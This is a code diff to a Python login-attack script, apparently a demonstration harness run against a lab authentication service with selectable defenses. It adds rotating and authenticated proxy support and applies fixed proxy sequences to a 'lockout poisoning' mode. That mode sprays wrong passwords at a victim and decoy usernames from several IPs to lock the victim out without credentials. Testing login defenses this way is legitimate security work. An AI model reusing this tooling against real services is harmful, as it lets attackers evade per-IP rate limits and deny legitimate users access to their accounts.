@@ -108,19 +108,31 @@ class ApiError(RuntimeError):
 
 class Api:
     def __init__(self, base: str, timeout: float = 10.0,
-                 proxies: list[str] | None = None, fixed_proxy: bool = False) -> None:
+                 proxies: list[str] | None = None, fixed_proxy: bool = False,
+                 proxy_sequence: list[int] | None = None) -> None:
         self.base = base.rstrip("/")
         self.timeout = timeout
         self.proxies = proxies or []
         self.fixed_proxy = fixed_proxy
+        self.proxy_sequence = proxy_sequence
+        self._proxy_index = 0
+
+    def set_proxy_sequence(self, sequence: list[int] | None) -> None:
+        self.proxy_sequence = sequence
         self._proxy_index = 0
 
     def _open(self):
         if not self.proxies:
             return urllib.request.urlopen
-        proxy = self.proxies[0] if self.fixed_proxy else self.proxies[self._proxy_index % len(self.proxies)]
-        if not self.fixed_proxy:
+        if self.fixed_proxy:
+            proxy_index = 0
+        elif self.proxy_sequence:
+            proxy_index = self.proxy_sequence[self._proxy_index % len(self.proxy_sequence)]
             self._proxy_index += 1
+        else:
+            proxy_index = self._proxy_index % len(self.proxies)
+            self._proxy_index += 1
+        proxy = self.proxies[proxy_index]
         return urllib.request.build_opener(
             urllib.request.ProxyHandler({"http": proxy, "https": proxy})
         ).open
@@ -445,6 +457,8 @@ def run_poison(api: Api, args: argparse.Namespace, defense: str,
         act_header(*act, "LOCKOUT POISONING",
                    "7 failures, 3 IPs, 2 fake usernames + the victim; no valid credential needed")
     reset_lab(api, defense, "Lockout poisoning - 7 failures, 3 sources, 2 decoy usernames")
+    if len(api.proxies) >= 4:
+        api.set_proxy_sequence([0, 0, 1, 1, 1, 2, 2, 3])
     print(f"  {dim('[*]')} spraying distinct wrong passwords at xuanphong01 + acctX + acctY")
     for user, password in _poison_events():
         attempt(api, user, password, args)
@@ -459,6 +473,8 @@ def run_poison(api: Api, args: argparse.Namespace, defense: str,
         print()
         print(f"  {dim('[*]')} phase 2: same WRONG password on xuanphong01 + acctX + acctY")
         reset_lab(api, "v2", "Same-wrong-password poisoning - real-tag binding")
+        if len(api.proxies) >= 4:
+            api.set_proxy_sequence([0, 1, 2, 3])
         for index, user in enumerate(("xuanphong01", "acctX", "acctY")):
             attempt(api, user, "Poison2026!", args)
         status2, _ = attempt(api, args.target_user, args.password, args)
@@ -586,7 +602,13 @@ def load_proxies(path: str | None) -> list[str]:
             line = raw.strip()
             if not line or line.startswith("#"):
                 continue
-            parts = line.split(":", 3)
+            if "@" in line:
+                credentials, endpoint = line.rsplit("@", 1)
+                user, separator, password = credentials.partition(":")
+                host, separator2, port = endpoint.rpartition(":")
+                parts = [host, port, user, password] if separator and separator2 else []
+            else:
+                parts = line.split(":", 3)
             if (len(parts) != 4 or not parts[0] or not parts[1].isdigit()
                     or not parts[2] or not parts[3]):
                 raise ValueError(
@@ -674,7 +696,7 @@ def main(argv: list[str] | None = None) -> int:
         args.users.append(args.target_user)
 
     try:
-        proxy_file = STICKY_PROXY_FILE if args.mode == "brute" else PROXY_FILE
+        proxy_file = STICKY_PROXY_FILE if args.mode in ("brute", "poison") else PROXY_FILE
         args.proxies = load_proxies(str(proxy_file))
     except (OSError, ValueError) as exc:
         parser.error(str(exc))
